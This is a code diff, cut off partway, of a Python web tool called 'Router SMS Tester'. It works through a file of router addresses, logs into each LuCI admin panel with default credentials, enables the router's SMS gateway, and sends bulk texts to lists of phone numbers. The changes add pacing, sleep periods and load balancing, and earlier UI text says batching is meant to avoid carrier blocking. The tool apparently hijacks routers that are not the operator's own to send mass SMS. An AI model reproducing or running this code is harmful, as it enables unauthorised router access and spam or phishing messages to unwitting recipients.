@@ -1,14 +1,15 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-As3ad Platform - Router SMS Tester
-Sends SMS through each router in batches, logging each batch in real-time.
+As3ad Platform - Router SMS Tester (Marathon + Gentle Strategies + Load Balancing)
+Optimized for weak routers (TR1905) to prevent hangs and timeouts.
 """
 
 import os
 import json
 import time
 import random
+import math
 import threading
 from datetime import datetime
 from concurrent.futures import ThreadPoolExecutor, as_completed
@@ -51,27 +52,28 @@ current_job = {
     "current_target": "",
     "started_at": None,
     "messages_per_ip": 1,
-    "workers": 4,
-    "delay_min": 8,
-    "delay_max": 18,
-    "phones_per_batch": 5,
-    "batch_delay_min": 10,
-    "batch_delay_max": 20,
+    "workers": 1,
+    "delay_min": 10,
+    "delay_max": 20,
+    "phones_per_batch": 4,
+    "batch_delay_min": 30,
+    "batch_delay_max": 45,
+    "deep_sleep_after": 5,
+    "deep_sleep_min": 180,
+    "deep_sleep_max": 240,
+    "distribute_phones": True,
     "phones": [],
     "mode": "number",
 }
 
 # ====================== Helpers ======================
-
 def load_json(path, default=None):
-    if default is None:
-        default = {}
+    if default is None: default = {}
     if os.path.exists(path):
         try:
             with open(path, "r", encoding="utf-8") as f:
                 return json.load(f)
-        except Exception:
-            pass
+        except Exception: pass
     return default
 
 def save_json(path, data):
@@ -79,24 +81,19 @@ def save_json(path, data):
         json.dump(data, f, ensure_ascii=False, indent=2)
 
 def load_lines(path):
-    if not os.path.exists(path):
-        return []
+    if not os.path.exists(path): return []
     with open(path, "r", encoding="utf-8", errors="ignore") as f:
         return [line.strip() for line in f if line.strip() and not line.startswith("#")]
 
 def append_line(path, line):
     with open(path, "a", encoding="utf-8") as f:
-        f.write(line + "\n")
-        f.flush()
-        try:
-            os.fsync(f.fileno())
-        except Exception:
-            pass
+        f.write(line + "\n"); f.flush()
+        try: os.fsync(f.fileno())
+        except Exception: pass
 
 def normalize_target(target):
     target = target.strip()
-    if not target:
-        return None
+    if not target: return None
     if ":" in target:
         host, port = target.rsplit(":", 1)
         return f"{host.strip()}:{port.strip()}"
@@ -104,10 +101,8 @@ def normalize_target(target):
 
 def normalize_phone(phone):
     phone = (phone or "").strip()
-    if not phone:
-        return None
-    for ch in (" ", "-", "(", ")", "\t"):
-        phone = phone.replace(ch, "")
+    if not phone: return None
+    for ch in (" ", "-", "(", ")", "\t"): phone = phone.replace(ch, "")
     return phone or None
 
 def load_checked():
@@ -115,8 +110,7 @@ def load_checked():
     for line in load_lines(CHECKED_FILE):
         key = line.split("|")[0].strip()
         n = normalize_target(key)
-        if n:
-            s.add(n)
+        if n: s.add(n)
     return s
 
 def load_success_count():
@@ -126,10 +120,8 @@ def append_operation(op):
     with open(OPERATIONS_FILE, "a", encoding="utf-8") as f:
         f.write(json.dumps(op, ensure_ascii=False) + "\n")
         f.flush()
-        try:
-            os.fsync(f.fileno())
-        except Exception:
-            pass
+        try: os.fsync(f.fileno())
+        except Exception: pass
 
 def load_operations():
     ops = []
@@ -137,32 +129,25 @@ def load_operations():
         with open(OPERATIONS_FILE, "r", encoding="utf-8", errors="ignore") as f:
             for line in f:
                 line = line.strip()
-                if not line:
-                    continue
-                try:
-                    ops.append(json.loads(line))
-                except Exception:
-                    pass
+                if not line: continue
+                try: ops.append(json.loads(line))
+                except Exception: pass
     return ops
 
 # ====================== Router Logic ======================
-
 def router_login(session, host, port):
     for protocol in ("https", "http"):
         try:
             base = f"{protocol}://{host}:{port}"
             url = f"{base}/cgi-bin/luci"
-            data = {
-                "luci_username": DEFAULT_ROUTER_USER,
-                "luci_password": DEFAULT_ROUTER_PASS
-            }
+            data = {"luci_username": DEFAULT_ROUTER_USER, "luci_password": DEFAULT_ROUTER_PASS}
             headers = {
                 "Content-Type": "application/x-www-form-urlencoded",
-                "Origin": base,
-                "Referer": url,
+                "Origin": base, "Referer": url,
                 "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36"
             }
-            r = session.post(url, data=data, headers=headers, timeout=12, allow_redirects=False)
+            # Timeout = 45s (Gentle)
+            r = session.post(url, data=data, headers=headers, timeout=45, allow_redirects=False)
             if r.status_code in (301, 302):
                 loc = r.headers.get("Location", "")
                 if "stok=" in loc:
@@ -178,105 +163,69 @@ def router_login(session, host, port):
 def enable_sms_gateway(session, protocol, host, port, stok):
     base = f"{protocol}://{host}:{port}"
     url = f"{base}/cgi-bin/luci/;stok={stok}/admin/services/sms/smsgateway"
-    headers = {
-        "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36",
-        "Origin": base,
-        "Referer": url + "/",
-    }
-    try:
-        session.get(url + "/", headers=headers, timeout=10)
-    except Exception:
-        pass
-
+    headers = {"User-Agent": "Mozilla/5.0", "Origin": base, "Referer": url + "/"}
+    try: session.get(url + "/", headers=headers, timeout=45)
+    except Exception: pass
     try:
         files = {
-            "cbi.submit": (None, "1"),
-            "cbi.cbe.sms.gateway.enabled": (None, "1"),
-            "cbid.sms.gateway.enabled": (None, "1"),
-            "cbid.sms.gateway.username": (None, DEFAULT_SMS_USER),
-            "cbid.sms.gateway.password": (None, DEFAULT_SMS_PASS),
-            "cbi.apply": (None, "Save & Apply")
+            "cbi.submit": (None, "1"), "cbi.cbe.sms.gateway.enabled": (None, "1"),
+            "cbid.sms.gateway.enabled": (None, "1"), "cbid.sms.gateway.username": (None, DEFAULT_SMS_USER),
+            "cbid.sms.gateway.password": (None, DEFAULT_SMS_PASS), "cbi.apply": (None, "Save & Apply")
         }
-        r = session.post(url, files=files, headers=headers, timeout=15)
-        if r.status_code == 200:
-            return True
-    except Exception:
-        pass
-
-    try:
-        data = {
-            "cbi.submit": "1",
-            "cbi.cbe.sms.gateway.enabled": "1",
-            "cbid.sms.gateway.enabled": "1",
-            "cbid.sms.gateway.username": DEFAULT_SMS_USER,
-            "cbid.sms.gateway.password": DEFAULT_SMS_PASS,
-            "cbi.apply": "Save & Apply"
-        }
-        headers["Content-Type"] = "application/x-www-form-urlencoded"
-        r = session.post(url, data=data, headers=headers, timeout=15)
-        if r.status_code == 200:
-            return True
-    except Exception:
-        pass
+        r = session.post(url, files=files, headers=headers, timeout=45)
+        if r.status_code == 200: return True
+    except Exception: pass
     return False
 
 def send_sms(session, protocol, host, port, phone, text):
     url = f"{protocol}://{host}:{port}/cgi-bin/sms_send"
-    params = {
-        "username": DEFAULT_SMS_USER,
-        "password": DEFAULT_SMS_PASS,
-        "number": phone,
-        "text": text
-    }
+    params = {"username": DEFAULT_SMS_USER, "password": DEFAULT_SMS_PASS, "number": phone, "text": text}
     try:
-        r = session.get(url, params=params, timeout=12)
+        # Timeout = 45s (Gentle)
+        r = session.get(url, params=params, timeout=45)
         return r.status_code == 200, (r.text or "")[:120]
     except Exception as e:
         return False, str(e)[:120]
 
+def check_router_alive(session, protocol, host, port):
+    try:
+        r = session.get(f"{protocol}://{host}:{port}/cgi-bin/luci", timeout=15)
+        return r.status_code == 200
+    except:
+        return False
+
 def process_one_target(target, seq_num, phones, messages_per_ip,
                        delay_min, delay_max, texts_list,
                        phones_per_batch, batch_delay_min, batch_delay_max,
+                       deep_sleep_after, deep_sleep_min, deep_sleep_max,
                        stop_event):
-    """
-    Process one router. Sends batches and logs each batch immediately.
-    """
     full = normalize_target(target)
-    if not full:
-        return full, False, "INVALID TARGET"
+    if not full: return full, False, "INVALID TARGET"
+    if not phones: return full, True, "NO PHONES ASSIGNED"
 
     host, port = full.split(":")
     session = requests.Session()
     session.verify = False
 
     protocol, stok = router_login(session, host, port)
-    if not stok:
-        return full, False, "LOGIN FAIL"
+    if not stok: return full, False, "LOGIN FAIL"
 
     if not enable_sms_gateway(session, protocol, host, port, stok):
-        time.sleep(1)
+        time.sleep(5)
         if not enable_sms_gateway(session, protocol, host, port, stok):
             return full, False, "GATEWAY FAIL"
 
-    time.sleep(1.5)
+    time.sleep(5) # Initial grace period
 
-    # Determine texts for each round
     mode = "text" if texts_list else "number"
     round_texts = []
     for i in range(messages_per_ip):
         if texts_list:
             base_text = random.choice(texts_list)
-            if messages_per_ip > 1:
-                round_texts.append(f"{base_text} ({i+1})")
-            else:
-                round_texts.append(base_text)
+            round_texts.append(f"{base_text} ({i+1})" if messages_per_ip > 1 else base_text)
         else:
-            if messages_per_ip == 1:
-                round_texts.append(str(seq_num))
-            else:
-                round_texts.append(f"{seq_num}-{i+1}")
+            round_texts.append(str(seq_num) if messages_per_ip == 1 else f"{seq_num}-{i+1}")
 
-    # Split phones into batches
     phones_per_batch = max(1, phones_per_batch)
     batches = [phones[i:i+phones_per_batch] for i in range(0, len(phones), phones_per_batch)]
     
@@ -284,48 +233,43 @@ def process_one_target(target, seq_num, phones, messages_per_ip,
     total_sends = 0
 
     for i, text in enumerate(round_texts):
-        if stop_event.is_set():
-            break
+        if stop_event.is_set(): break
         for batch_idx, batch in enumerate(batches):
-            if stop_event.is_set():
-                break
-                
-            # Process a single batch
+            if stop_event.is_set(): break
+            
             batch_results = []
             for phone in batch:
-                if stop_event.is_set():
-                    break
-                ok, _ = send_sms(session, protocol, host, port, phone, text)
-                batch_results.append({
-                    "phone": phone,
-                    "text": text,
-                    "ok": bool(ok),
-                    "round": i + 1,
-                    "batch": batch_idx + 1,
-                })
-                time.sleep(0.5)
+                if stop_event.is_set(): break
+                ok, err = send_sms(session, protocol, host, port, phone, text)
                 
-            # --- REAL-TIME LOGGING ---
-            # Log this specific batch immediately so the user sees it in /logs
+                # Cooling down logic
+                if not ok and ("timed out" in err or "Timeout" in err or "Connection" in err):
+                    with job_lock:
+                        current_job["current_target"] = f"{full} (Cooling down after timeout...)"
+                        save_json(JOB_STATUS_FILE, current_job)
+                    time.sleep(120)
+                    if not check_router_alive(session, protocol, host, port):
+                        time.sleep(60)
+                        
+                batch_results.append({
+                    "phone": phone, "text": text, "ok": bool(ok), "round": i + 1, "batch": batch_idx + 1,
+                })
+                # Micro-delay between numbers
+                time.sleep(5)
+                
+            # Log batch immediately
             op = {
                 "ts": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-                "target": full,
-                "seq": seq_num,
-                "mode": mode,
-                "round": i + 1,
-                "batch": batch_idx + 1,
-                "total_batches": len(batches),
+                "target": full, "seq": seq_num, "mode": mode,
+                "round": i + 1, "batch": batch_idx + 1, "total_batches": len(batches),
                 "results": batch_results,
             }
             append_operation(op)
 
-            # Update current job status so the dashboard shows "Batch X/Y"
             with job_lock:
                 current_job["current_target"] = f"{full} (Batch {batch_idx+1}/{len(batches)})"
                 save_json(JOB_STATUS_FILE, current_job)
-            # -------------------------
 
-            # Calculate totals
             total_success += sum(1 for r in batch_results if r["ok"])
             total_sends += len(batch_results)
 
@@ -333,66 +277,49 @@ def process_one_target(target, seq_num, phones, messages_per_ip,
             if batch_idx < len(batches) - 1 and not stop_event.is_set():
                 time.sleep(random.uniform(batch_delay_min, batch_delay_max))
                 
-        # Delay between rounds
-        if i < len(round_texts) - 1 and not stop_event.is_set():
-            time.sleep(random.uniform(delay_min, delay_max))
+            # Deep Sleep
+            if deep_sleep_after > 0 and (batch_idx + 1) % deep_sleep_after == 0 and batch_idx < len(batches) - 1:
+                sleep_time = random.uniform(deep_sleep_min, deep_sleep_max)
+                with job_lock:
+                    current_job["current_target"] = f"{full} (Deep Sleep: {int(sleep_time)}s)"
+                    save_json(JOB_STATUS_FILE, current_job)
+                time.sleep(sleep_time)
 
     if total_success > 0:
         return full, True, f"SENT {total_success}/{total_sends} (id={seq_num})"
     return full, False, "SMS FAIL"
 
 # ====================== Job Runner ======================
-
 def run_job(phones, messages_per_ip, workers, delay_min, delay_max,
             phones_per_batch, batch_delay_min, batch_delay_max,
-            selected_targets=None):
+            deep_sleep_after, deep_sleep_min, deep_sleep_max,
+            distribute_phones, selected_targets=None):
     global current_job
-
     texts_list = load_lines(TEXTS_FILE)
-
     stop_event = threading.Event()
+    
     with job_lock:
         current_job.update({
-            "stop_requested": False,
-            "running": True,
+            "stop_requested": False, "running": True,
             "started_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-            "phones": phones,
-            "messages_per_ip": messages_per_ip,
-            "workers": workers,
-            "delay_min": delay_min,
-            "delay_max": delay_max,
-            "phones_per_batch": phones_per_batch,
-            "batch_delay_min": batch_delay_min,
-            "batch_delay_max": batch_delay_max,
-            "done": 0,
-            "success": 0,
-            "failed": 0,
-            "mode": "text" if texts_list else "number",
+            "phones": phones, "messages_per_ip": messages_per_ip, "workers": workers,
+            "delay_min": delay_min, "delay_max": delay_max,
+            "phones_per_batch": phones_per_batch, "batch_delay_min": batch_delay_min, "batch_delay_max": batch_delay_max,
+            "deep_sleep_after": deep_sleep_after, "deep_sleep_min": deep_sleep_min, "deep_sleep_max": deep_sleep_max,
+            "distribute_phones": distribute_phones,
+            "done": 0, "success": 0, "failed": 0, "mode": "text" if texts_list else "number",
         })
 
     all_targets = load_lines(TARGETS_FILE)
-
-    seq_map = {}
-    for i, t in enumerate(all_targets):
-        key = normalize_target(t)
-        if key:
-            seq_map[key] = i + 1
-
+    seq_map = {normalize_target(t): i + 1 for i, t in enumerate(all_targets) if normalize_target(t)}
     already = load_checked()
-
-    selected_set = None
-    if selected_targets is not None:
-        selected_set = set(normalize_target(t) for t in selected_targets if t)
+    selected_set = set(normalize_target(t) for t in selected_targets if t) if selected_targets else None
 
     remaining = []
     for t in all_targets:
         key = normalize_target(t)
-        if not key:
-            continue
-        if key in already:
-            continue
-        if selected_set is not None and key not in selected_set:
-            continue
+        if not key or key in already: continue
+        if selected_set is not None and key not in selected_set: continue
         remaining.append(t)
 
     with job_lock:
@@ -405,23 +332,28 @@ def run_job(phones, messages_per_ip, workers, delay_min, delay_max,
             save_json(JOB_STATUS_FILE, current_job)
         return
 
+    # --- LOAD BALANCING LOGIC ---
+    target_phones_map = {}
+    if distribute_phones and len(remaining) > 0:
+        # Distribute equally
+        chunk_size = math.ceil(len(phones) / len(remaining))
+        for idx, t in enumerate(remaining):
+            start_idx = idx * chunk_size
+            target_phones_map[t] = phones[start_idx : start_idx + chunk_size]
+    else:
+        # Send to ALL phones for each router
+        for t in remaining:
+            target_phones_map[t] = phones
+    # ----------------------------
+
     def worker_wrapper(target):
-        if current_job.get("stop_requested"):
-            stop_event.set()
-            return None
-        
-        with job_lock:
-            current_job["current_target"] = target
-            save_json(JOB_STATUS_FILE, current_job)
-            
+        if current_job.get("stop_requested"): return None
         key = normalize_target(target)
-        seq_num = seq_map.get(key, 0)
-        
+        assigned_phones = target_phones_map.get(target, [])
         return process_one_target(
-            target, seq_num, phones, messages_per_ip,
-            delay_min, delay_max, texts_list,
+            target, seq_map.get(key, 0), assigned_phones, messages_per_ip, delay_min, delay_max, texts_list,
             phones_per_batch, batch_delay_min, batch_delay_max,
-            stop_event
+            deep_sleep_after, deep_sleep_min, deep_sleep_max, stop_event
         )
 
     try:
@@ -432,11 +364,9 @@ def run_job(phones, messages_per_ip, workers, delay_min, delay_max,
                     stop_event.set()
                     break
                 result = future.result()
-                if result is None:
-                    continue
+                if result is None: continue
                 target, ok, msg = result
                 append_line(CHECKED_FILE, target)
-                
                 with job_lock:
                     current_job["done"] += 1
                     if ok:
@@ -446,8 +376,7 @@ def run_job(phones, messages_per_ip, workers, delay_min, delay_max,
                         current_job["failed"] += 1
                     save_json(JOB_STATUS_FILE, current_job)
     except Exception as e:
-        with job_lock:
-            current_job["current_target"] = f"ERROR: {e}"
+        with job_lock: current_job["current_target"] = f"ERROR: {e}"
     finally:
         with job_lock:
             current_job["running"] = False
@@ -455,7 +384,6 @@ def run_job(phones, messages_per_ip, workers, delay_min, delay_max,
             save_json(JOB_STATUS_FILE, current_job)
 
 # ====================== UI ======================
-
 LOGIN_HTML = """
 <!DOCTYPE html>
 <html lang="en" dir="ltr">
@@ -552,11 +480,12 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 .targets-toolbar .count{color:var(--primary);font-weight:700}
 .phones-count{font-size:12px;color:var(--muted);margin-top:6px}
 .phones-count b{color:var(--primary)}
-.mode-badge{display:inline-block;padding:3px 10px;border-radius:20px;font-size:11px;font-weight:900;margin-left:8px}
-.mode-number{background:rgba(0,240,255,.15);color:var(--primary);border:1px solid rgba(0,240,255,.35)}
-.mode-text{background:rgba(16,185,129,.15);color:var(--success);border:1px solid rgba(16,185,129,.35)}
 .batch-hint{background:rgba(245,158,11,.08);border:1px solid rgba(245,158,11,.3);border-radius:10px;padding:12px;font-size:13px;line-height:1.7;margin-top:8px}
 .batch-hint b{color:var(--warning)}
+.toggle-box{display:flex; align-items:flex-start; gap:12px; background:rgba(16,185,129,.1); border:1px solid rgba(16,185,129,.3); padding:14px; border-radius:10px; margin-bottom:16px;}
+.toggle-box input[type=checkbox]{width:22px; height:22px; margin-top:2px; cursor:pointer; accent-color: var(--success);}
+.toggle-box label{color:var(--text); font-size:14px; cursor:pointer; margin:0;}
+.toggle-box .desc{color:var(--muted); font-size:12px; font-weight:normal; margin-top:2px;}
 @media(max-width:700px){.row,.stat{grid-template-columns:1fr 1fr}.stat{grid-template-columns:1fr 1fr}}
 </style>
 </head>
@@ -573,8 +502,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
   <h1>Router SMS Tester</h1>
 
   <div class="info">
-    Each router sends a numbered SMS (or a custom text) to <b>every</b> phone in your list,
-    <b>split into small batches</b> to avoid carrier blocking.
+    Each router sends a numbered SMS (or a custom text) to <b>every</b> phone in your list.
     Open the <a href="/logs">Operations Log</a> to see exactly what was sent.
   </div>
 
@@ -643,50 +571,60 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
       <button class="btn btn-w" onclick="clearTexts()">🗑 Clear Texts</button>
       <span id="textsInfo" style="font-size:13px;color:var(--muted);align-self:center"></span>
     </div>
-    <div class="info" style="margin-top:14px;margin-bottom:0">
-      <b>Mode:</b> <span id="currentMode" class="mode-badge mode-number">Number</span><br>
-      <b>If a text file is loaded</b> → each router sends a <u>random text</u> from it.<br>
-      <b>If no text file</b> → each router sends its <b>sequence number</b>.
-    </div>
   </div>
 
   <!-- 4. Settings -->
   <div class="card">
-    <div class="card-title">4) Sending Settings</div>
+    <div class="card-title">4) Marathon Sending Settings (For Weak Routers)</div>
+    
+    <!-- New Toggle for Distribution -->
+    <div class="toggle-box">
+      <input type="checkbox" id="distributePhones" checked>
+      <label for="distributePhones">
+        <b>Distribute phones equally among selected routers (Load Balancing)</b>
+        <div class="desc">If checked: Each router will send to a subset of the numbers (e.g., 3 routers + 120 numbers = 40 per router).<br>If unchecked: Every router will send to ALL numbers.</div>
+      </label>
+    </div>
+
     <div class="row">
       <div class="fg">
         <label>Messages per router</label>
         <input type="number" id="msgPerIp" value="1" min="1" max="20">
       </div>
       <div class="fg">
-        <label>Concurrent workers (3-8)</label>
-        <input type="number" id="workers" value="4" min="1" max="8">
+        <label>Workers (Use 1 or 2 for stability)</label>
+        <input type="number" id="workers" value="1" min="1" max="4">
       </div>
     </div>
     <div class="row">
       <div class="fg">
-        <label>Phones per batch</label>
-        <input type="number" id="phonesPerBatch" value="5" min="1" max="50">
+        <label>Phones per batch (Keep it small: 3-5)</label>
+        <input type="number" id="phonesPerBatch" value="4" min="1" max="10">
       </div>
       <div class="fg">
-        <label>Delay between batches (seconds)</label>
+        <label>Delay between batches (min-max sec)</label>
         <div style="display:flex;gap:8px">
-          <input type="number" id="batchDelayMin" value="10" min="1" max="300" placeholder="min sec">
-          <input type="number" id="batchDelayMax" value="20" min="1" max="300" placeholder="max sec">
+          <input type="number" id="batchDelayMin" value="30" min="10" max="300" placeholder="min sec">
+          <input type="number" id="batchDelayMax" value="45" min="15" max="300" placeholder="max sec">
         </div>
       </div>
     </div>
-    <div class="fg">
-      <label>Delay between rounds (if messages per router &gt; 1) (seconds)</label>
-      <div style="display:flex;gap:8px">
-        <input type="number" id="delayMin" value="8" min="3" max="60" placeholder="min sec">
-        <input type="number" id="delayMax" value="18" min="5" max="90" placeholder="max sec">
+    <div class="row" style="border-top: 1px solid #1e293b; padding-top: 14px; margin-top: 14px;">
+      <div class="fg">
+        <label>Deep Sleep every X batches (0 to disable)</label>
+        <input type="number" id="deepSleepAfter" value="5" min="0" max="20">
+      </div>
+      <div class="fg">
+        <label>Deep Sleep duration (min-max sec)</label>
+        <div style="display:flex;gap:8px">
+          <input type="number" id="deepSleepMin" value="180" min="30" max="600" placeholder="min sec">
+          <input type="number" id="deepSleepMax" value="240" min="60" max="600" placeholder="max sec">
+        </div>
       </div>
     </div>
+    
     <div class="batch-hint">
-      <b>ℹ How batching works:</b>
-      With <b>50 phones</b> and <b>5 per batch</b> → each router sends 5 SMS, waits, sends 5 more, waits…
-      until all 50 are done. This protects the router from being blocked by the carrier.
+      <b>ℹ Marathon Mode Active:</b> This strategy adds random delays, handles timeouts gently, and puts routers to "Deep Sleep" periodically to prevent crashes when sending to many numbers.
     </div>
   </div>
 
@@ -707,8 +645,6 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 <script>
 let allTargets = [];
 let checkedTargets = new Set();
-
-/* ---------- Targets ---------- */
 
 async function saveTargets(){
   const file = document.getElementById('targetsFile').files[0];
@@ -788,8 +724,6 @@ function exportSelected(){
   URL.revokeObjectURL(url);
 }
 
-/* ---------- Phones ---------- */
-
 function loadPhonesFromFile(input){
   const f = input.files[0];
   if(!f) return;
@@ -833,8 +767,6 @@ function getPhonesList(){
     .split('\\n').map(s => s.trim()).filter(Boolean);
 }
 
-/* ---------- Texts ---------- */
-
 function loadTextsFromFile(input){
   const f = input.files[0];
   if(!f) return;
@@ -851,18 +783,6 @@ function updateTextsCount(){
   const n = document.getElementById('textsInput').value
     .split('\\n').map(s => s.trim()).filter(Boolean).length;
   document.getElementById('textsCount').innerText = n;
-  updateModeBadge(n);
-}
-
-function updateModeBadge(n){
-  const el = document.getElementById('currentMode');
-  if(n > 0){
-    el.textContent = 'Text';
-    el.className = 'mode-badge mode-text';
-  } else {
-    el.textContent = 'Number';
-    el.className = 'mode-badge mode-number';
-  }
 }
 
 document.getElementById('textsInput')?.addEventListener('input', updateTextsCount);
@@ -876,7 +796,6 @@ async function loadTexts(){
     document.getElementById('textsPreviewBox').style.display = 'block';
   }
   document.getElementById('textsCount').innerText = texts.length;
-  updateModeBadge(texts.length);
 }
 
 async function saveTexts(){
@@ -889,7 +808,6 @@ async function saveTexts(){
   });
   const d = await r.json();
   document.getElementById('textsInfo').innerText = d.message || '';
-  updateModeBadge(texts.length);
 }
 
 async function clearTexts(){
@@ -898,10 +816,7 @@ async function clearTexts(){
   document.getElementById('textsInput').value = '';
   document.getElementById('textsPreviewBox').style.display = 'none';
   document.getElementById('textsInfo').innerText = 'Texts cleared — number mode active';
-  updateModeBadge(0);
 }
-
-/* ---------- Job control ---------- */
 
 async function startJob(){
   const phones = getPhonesList();
@@ -914,12 +829,15 @@ async function startJob(){
   const body = {
     phones,
     messages_per_ip: parseInt(document.getElementById('msgPerIp').value)||1,
-    workers: parseInt(document.getElementById('workers').value)||4,
-    delay_min: parseInt(document.getElementById('delayMin').value)||8,
-    delay_max: parseInt(document.getElementById('delayMax').value)||18,
-    phones_per_batch: parseInt(document.getElementById('phonesPerBatch').value)||5,
-    batch_delay_min: parseInt(document.getElementById('batchDelayMin').value)||10,
-    batch_delay_max: parseInt(document.getElementById('batchDelayMax').value)||20,
+    workers: parseInt(document.getElementById('workers').value)||1,
+    delay_min: 10, delay_max: 20,
+    phones_per_batch: parseInt(document.getElementById('phonesPerBatch').value)||4,
+    batch_delay_min: parseInt(document.getElementById('batchDelayMin').value)||30,
+    batch_delay_max: parseInt(document.getElementById('batchDelayMax').value)||45,
+    deep_sleep_after: parseInt(document.getElementById('deepSleepAfter').value)||0,
+    deep_sleep_min: parseInt(document.getElementById('deepSleepMin').value)||180,
+    deep_sleep_max: parseInt(document.getElementById('deepSleepMax').value)||240,
+    distribute_phones: document.getElementById('distributePhones').checked,
     selected_targets: selected
   };
   const r = await fetch('/api/start', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify(body)});
@@ -959,7 +877,7 @@ async function refreshStatus(){
   if(d.current_target) line += ' | ' + d.current_target;
   if(d.started_at) line += ' | Started: ' + d.started_at;
   if(d.mode) line += ' | Mode: ' + d.mode;
-  if(d.phones_per_batch) line += ' | Batch: ' + d.phones_per_batch;
+  if(d.distribute_phones) line += ' | Load Balancing: ON';
   document.getElementById('statusLine').innerText = line;
   document.getElementById('btnStart').disabled = !!d.running;
   document.getElementById('btnStop').disabled = !d.running;
@@ -1010,39 +928,23 @@ body{background:var(--bg);color:var(--text);min-height:100vh}
 .nav-links a{text-decoration:none;font-weight:700;font-size:14px}
 .nav-links .home-link{color:var(--primary)}
 .nav-links .logout{color:var(--danger)}
-.wrap{max-width:1100px;margin:0 auto;padding:28px 18px}
+.wrap{max-width:960px;margin:0 auto;padding:28px 18px}
 h1{font-size:24px;font-weight:900;margin-bottom:18px}
 .info{background:rgba(0,240,255,.05);border:1px solid rgba(0,240,255,.18);border-radius:10px;padding:14px;font-size:13px;line-height:1.7;margin-bottom:16px}
 .btn{padding:12px 16px;border:none;border-radius:10px;font-weight:800;cursor:pointer;font-size:13px;display:inline-flex;align-items:center;gap:6px}
 .btn-p{background:var(--primary);color:#000}
 .btn-w{background:var(--warning);color:#000}
 .btn-d{background:var(--danger);color:#fff}
-.btn-sm{padding:6px 12px;font-size:12px}
 .btns{display:flex;flex-wrap:wrap;gap:10px;margin-bottom:18px}
-.log-entry{background:var(--panel);border:1px solid var(--border);border-radius:12px;margin-bottom:10px;overflow:hidden}
-.log-entry summary{cursor:pointer;padding:14px 18px;display:flex;align-items:center;gap:12px;list-style:none;flex-wrap:wrap}
-.log-entry summary::-webkit-details-marker{display:none}
-.log-entry summary::before{content:'▸';color:var(--primary);font-weight:900;transition:.2s;display:inline-block}
-.log-entry[open] summary::before{transform:rotate(90deg)}
-.log-entry[open] summary{border-bottom:1px solid var(--border)}
-.log-entry .seq{color:var(--primary);font-weight:900;font-size:15px;min-width:48px}
-.log-entry .target{font-family:monospace;font-size:13px;color:#cbd5e1}
-.log-entry .ts{color:var(--muted);font-size:11px;margin-left:auto;font-family:monospace}
-.log-entry .mode-badge{display:inline-block;padding:3px 10px;border-radius:20px;font-size:11px;font-weight:900}
-.mode-number{background:rgba(0,240,255,.15);color:var(--primary);border:1px solid rgba(0,240,255,.35)}
-.mode-text{background:rgba(16,185,129,.15);color:var(--success);border:1px solid rgba(16,185,129,.35)}
-.status-badge{display:inline-block;padding:3px 10px;border-radius:20px;font-size:11px;font-weight:900;margin-left:8px}
-.status-ok{background:rgba(16,185,129,.15);color:var(--success);border:1px solid rgba(16,185,129,.35)}
-.status-partial{background:rgba(245,158,11,.15);color:var(--warning);border:1px solid rgba(245,158,11,.35)}
-.status-fail{background:rgba(244,63,94,.15);color:var(--danger);border:1px solid rgba(244,63,94,.35)}
-.batch-badge{display:inline-block;padding:3px 10px;border-radius:20px;font-size:11px;font-weight:900;background:rgba(148,163,184,.15);color:#94a3b8;border:1px solid rgba(148,163,184,.3)}
-.results-table{width:100%;border-collapse:collapse;font-size:13px}
-.results-table th{background:rgba(0,0,0,.3);text-align:left;padding:10px 18px;font-size:12px;color:var(--muted);font-weight:800;border-bottom:1px solid var(--border)}
-.results-table td{padding:10px 18px;border-bottom:1px solid rgba(30,41,59,.5);font-family:monospace}
-.results-table tr:last-child td{border-bottom:none}
-.results-table .ok{color:var(--success);font-weight:900}
-.results-table .fail{color:var(--danger);font-weight:900}
-.results-table .text-cell{color:#94a3b8;font-family:'Cairo',sans-serif;font-size:13px}
+.log-item{background:var(--panel);border:1px solid var(--border);border-radius:12px;padding:14px 18px;margin-bottom:10px;display:flex;align-items:center;justify-content:space-between;flex-wrap:wrap;gap:12px}
+.log-item .seq{color:var(--primary);font-weight:900;font-size:15px;min-width:48px}
+.log-item .target{font-family:monospace;font-size:14px;color:#cbd5e1;flex:1}
+.log-item .ts{color:var(--muted);font-size:12px;font-family:monospace}
+.badge{display:inline-block;padding:4px 12px;border-radius:20px;font-size:12px;font-weight:900}
+.badge-ok{background:rgba(16,185,129,.15);color:var(--success);border:1px solid rgba(16,185,129,.35)}
+.badge-partial{background:rgba(245,158,11,.15);color:var(--warning);border:1px solid rgba(245,158,11,.35)}
+.badge-fail{background:rgba(244,63,94,.15);color:var(--danger);border:1px solid rgba(244,63,94,.35)}
+.badge-connect{background:rgba(0,240,255,.15);color:var(--primary);border:1px solid rgba(0,240,255,.35)}
 .empty{text-align:center;padding:40px;color:var(--muted);font-size:14px}
 </style>
 </head>
@@ -1056,16 +958,10 @@ h1{font-size:24px;font-weight:900;margin-bottom:18px}
 </div>
 
 <div class="wrap">
-  <h1>📋 Operations Log</h1>
-  <div class="info">
-    Every router processed is listed here — showing the exact text sent, to which phone number,
-    in which batch, and its status. This page updates live.
-  </div>
-
+  <h1>📋 Operations Log (Summary)</h1>
+  
   <div class="btns">
     <button class="btn btn-p" onclick="loadLogs()">🔄 Refresh</button>
-    <button class="btn btn-p" onclick="expandAll()">Expand All</button>
-    <button class="btn btn-w" onclick="collapseAll()">Collapse All</button>
     <button class="btn btn-p" onclick="exportLogs()">⬇ Export Logs</button>
     <button class="btn btn-d" onclick="clearLogs()">🗑 Clear Logs</button>
   </div>
@@ -1075,23 +971,20 @@ h1{font-size:24px;font-weight:900;margin-bottom:18px}
 </div>
 
 <script>
-let pollInterval = null;
-
 async function loadLogs(){
   const r = await fetch('/api/logs');
   const d = await r.json();
   const logs = d.logs || [];
 
   const totalTargets = logs.length;
-  const totalSends = logs.reduce((sum, l) => sum + (l.results?.length || 0), 0);
-  const totalOk = logs.reduce((sum, l) =>
